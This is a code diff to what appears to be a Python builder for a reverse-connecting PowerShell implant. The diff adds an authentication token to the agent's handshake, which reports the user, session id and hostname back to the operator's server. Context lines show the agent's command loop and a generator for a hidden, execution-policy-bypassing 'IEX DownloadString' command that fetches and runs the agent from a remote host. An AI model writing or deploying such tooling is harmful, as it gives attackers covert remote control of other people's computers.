@@ -31,6 +31,7 @@ $srv = '%(srv)s'
 $port = %(port)d
 $ver = '%(ver)s'
 $reconnect = %(reconnect)d
+$tk = '%(tk)s'
 $sid = (Get-Process -Id $PID).SessionId
 $hostname = $env:COMPUTERNAME
 # 自身路径：只有「落盘执行」（powershell -File x.ps1 / .\x.ps1）才有值；
@@ -74,7 +75,11 @@ while ($true) {
     $reader = New-Object IO.StreamReader($stream, [Text.Encoding]::ASCII)
     $writer = New-Object IO.StreamWriter($stream, [Text.Encoding]::ASCII)
     $writer.AutoFlush = $true
-    Send ('HELLO3 ' + (B64S ($ver + '|' + (whoami) + '|' + $sid + '|' + $hostname)))
+    if ($tk) {
+        Send ('HELLO4 ' + (B64S ($ver + '|' + (whoami) + '|' + $sid + '|' + $hostname + '|' + $tk)))
+    } else {
+        Send ('HELLO3 ' + (B64S ($ver + '|' + (whoami) + '|' + $sid + '|' + $hostname)))
+    }
     $bye = $false
 
     while ($true) {
@@ -293,10 +298,12 @@ while ($true) {
 """
 
 
-def build_agent_script(srv, port, reconnect=RECONNECT_S, version=PROTO_VERSION):
+def build_agent_script(srv, port, reconnect=RECONNECT_S, version=PROTO_VERSION,
+                       token=""):
     """生成目标端脚本：$srv 为回连地址，$port 为反连端口。"""
     return (AGENT_PS % {"srv": srv, "port": int(port), "ver": str(version),
-                        "reconnect": int(reconnect)}).encode("utf-8")
+                        "reconnect": int(reconnect),
+                        "tk": str(token or "")}).encode("utf-8")
 
 
 def build_agent_cmd3(http_host, http_port, path="/agent.ps1"):
@@ -309,4 +316,3 @@ def build_agent_cmd3(http_host, http_port, path="/agent.ps1"):
     url = "http://%s:%d%s" % (http_host, int(http_port), path)
     return ("powershell -NoProfile -WindowStyle Hidden -ExecutionPolicy Bypass "
             "-Command \"IEX((New-Object Net.WebClient).DownloadString('%s'))\"" % url)
-
